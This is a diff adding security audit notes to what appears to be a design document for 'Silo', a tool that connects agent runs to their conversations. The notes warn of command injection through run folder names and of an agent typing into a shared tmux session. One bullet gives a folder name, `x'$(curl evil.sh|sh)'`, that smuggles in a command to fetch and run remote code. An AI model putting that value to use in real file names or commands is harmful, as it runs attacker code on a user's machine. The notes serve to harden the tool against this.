@@ -17,3 +17,16 @@ The options:
 
 Recommended: build it. Going from a run that needs you to its conversation is what Silo's window is
 for.
+
+## Audit notes (December 2026)
+
+An agent's part, 2 December 2026, from `research/2026-12-02-traffic-denial-login-ssh-tla-audit` (on
+its audit branch, not yet on `main`).
+
+- **The command on your Mac carries only Silo's own ids.** A run's folder and conversation id come
+  from the computer. A folder named `x'$(curl evil.sh|sh)'` is a legal Linux name; placed in the
+  command your Mac's terminal runs through its shell, it runs `curl` on your Mac. A fixed command
+  inside the computer looks up the folder and the conversation from the run id.
+- **tmux in the computer belongs to the agent.** It can type into the session you attach to
+  (`tmux send-keys`), so a command waiting at the prompt may not be yours. The app says so where it
+  offers `ssh main.keep`.
